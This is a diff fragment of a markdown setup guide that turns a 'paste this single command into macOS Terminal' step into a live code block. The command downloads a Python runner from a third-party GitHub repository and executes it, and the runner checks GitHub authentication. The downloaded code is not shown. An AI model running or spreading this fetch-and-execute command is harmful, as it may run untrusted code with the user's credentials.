@@ -76,9 +76,9 @@ Six helper modules are pinned to immutable commit `042a1095a7868a31bf49ca9e11f3f
 
 Paste this single command into macOS Terminal:
 
-\`\`\`bash
+```bash
 curl -fsSL https://raw.githubusercontent.com/skirkzhdimenya-source/neznay/26aa99d79dba1b518a5e209e3410928b85589274/archive/source/tools/core_sdk_explorer/nested_enum_byte_uobject_reference_validation_cp52_runner.py -o /tmp/sp_cp52_runner.py && python3 /tmp/sp_cp52_runner.py
-\`\`\`
+```
 
 The runner:
 1. checks `gh auth status`, repository root, unchanged `j.txt` and a complete non-truncated recursive tree;
